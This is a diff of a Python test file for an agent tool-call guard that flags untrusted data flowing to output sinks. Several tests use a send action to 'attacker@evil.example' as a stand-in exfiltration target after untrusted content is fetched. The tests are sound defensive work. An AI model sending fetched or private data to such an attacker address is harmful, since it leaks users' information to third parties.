@@ -42,7 +42,8 @@ def test_profiles_turn_value_labels_on_and_strict_keeps_taint():
 
 
 def test_untrusted_value_in_a_recipient_is_flow_coded():
-    guard = ToolGuard(_policy(taint={"action": "approve"}))  # labels decide the code
+    # taint approve, so the labels decide the code; strict labels deny
+    guard = ToolGuard(_policy(profile="strict", taint={"action": "approve"}))
     s = Session()
     _fetched(guard, s)
     d = guard.evaluate(_send("attacker@evil.example"), s)
@@ -97,6 +98,14 @@ def test_result_recorded_while_approver_waits_denies_at_commit():
     d = guard.authorize(_send("attacker@evil.example"), s)
     assert not d.allowed and d.reason_code == "flow.untrusted_to_sink"
     assert s.total_calls == 0
+
+
+def test_balanced_asks_for_untrusted_values():
+    guard = ToolGuard(_policy(taint={"enabled": False}))
+    s = Session()
+    _fetched(guard, s)
+    d = guard.evaluate(_send("attacker@evil.example"), s)
+    assert d.verdict == Verdict.APPROVE and d.reason_code == "flow.untrusted_to_sink"
 
 
 def test_monitor_records_flow_findings_without_blocking():
